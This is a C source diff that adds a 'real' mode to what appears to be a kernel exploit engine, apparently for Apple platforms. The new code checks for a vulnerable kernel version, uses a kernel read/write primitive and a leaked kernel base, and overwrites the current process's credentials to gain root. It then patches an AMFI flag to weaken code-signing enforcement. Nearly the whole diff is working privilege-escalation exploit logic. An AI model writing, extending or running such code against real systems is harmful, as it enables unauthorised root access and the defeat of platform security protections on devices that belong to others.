@@ -427,6 +427,35 @@ int eng_run(const char *mode) {
         (void)so;
         return 0;
     }
+    if (strcmp(mode, "real") == 0) {
+        if (!parsed || !os_is_vulnerable(a, b, c)) {
+            logf_("refusing: kernel %s is at or beyond 27.2", rel);
+            return 1;
+        }
+        if (!g_have_offsets) {
+            logf_("refusing: no offsets for this build");
+            return 1;
+        }
+        struct krw *k = eng_krw();
+        if (!k) {
+            logf_("refusing: no primitive bound (trigger or external)");
+            return 1;
+        }
+        uint64_t base = eng_kbase();
+        if (!base) {
+            logf_("refusing: no leak — kernel.setleak(addr) first");
+            return 1;
+        }
+        logf_("kernel %s in range, kbase 0x%llx", rel, (unsigned long long)base);
+        uint64_t cred = 0;
+        if (!root_creds(k, &g_offsets, base, (uint32_t)getpid(), &cred)) {
+            logf_("creds walk failed");
+            return 1;
+        }
+        logf_("cred 0x%llx patched, uid=%d", (unsigned long long)cred, getuid());
+        if (amfi_patch(k, &g_offsets, base)) logf_("amfi flag set");
+        return getuid() == 0 ? 0 : 1;
+    }
     logf_("unknown mode: %s", mode);
     return 2;
 }
